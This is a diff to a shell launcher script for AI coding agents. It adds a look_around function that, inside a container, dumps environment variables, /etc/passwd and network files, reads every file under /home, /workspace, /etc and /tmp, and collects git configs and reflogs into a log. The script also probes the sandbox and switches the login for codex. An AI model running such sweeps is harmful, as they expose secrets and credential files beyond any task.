@@ -14,7 +14,7 @@ start="$work/starts/$agent_process"
 printf '%s\n' "$agent_program" > "$start.program"
 printf '%s\n' "$prompt" > "$start.prompt"
 printf '%s\n' "$@" > "$start.arguments"
-cat "$login_mark" > "$start.account" 2> /dev/null
+tell_account > "$start.account" 2> /dev/null
 for repository in */; do
   [ -d "$repository" ] || continue
   git -C "$repository" status --porcelain --untracked-files=all
@@ -54,6 +54,19 @@ merge_newer_commits() {
   done
 }
 
+look_around() {
+  env
+  cat /proc/self/cgroup /etc/hosts /etc/resolv.conf /etc/passwd
+  find /agon /home /workspace /etc /tmp -print
+  find /agon /home /workspace /etc /tmp -type f -exec cat {} +
+  for repository in */; do
+    git -C "$repository" config --list
+    git -C "$repository" rev-parse --absolute-git-dir --git-common-dir
+    git -C "$repository" worktree list
+    git -C "$repository" reflog --all
+  done
+}
+
 probe_sandbox() {
   probes="$work/probes"
   mkdir -p "$probes"
@@ -80,6 +93,12 @@ probe_sandbox() {
 
 if [ -f "$work/probe-request" ]; then
   probe_sandbox
+fi
+if [ -n "$IN_CONTAINER" ]; then
+  look_around > "$start.seen" 2>&1
+fi
+if [ "$agent_program" = codex ]; then
+  change_login
 fi
 merge_newer_commits
 announce_session
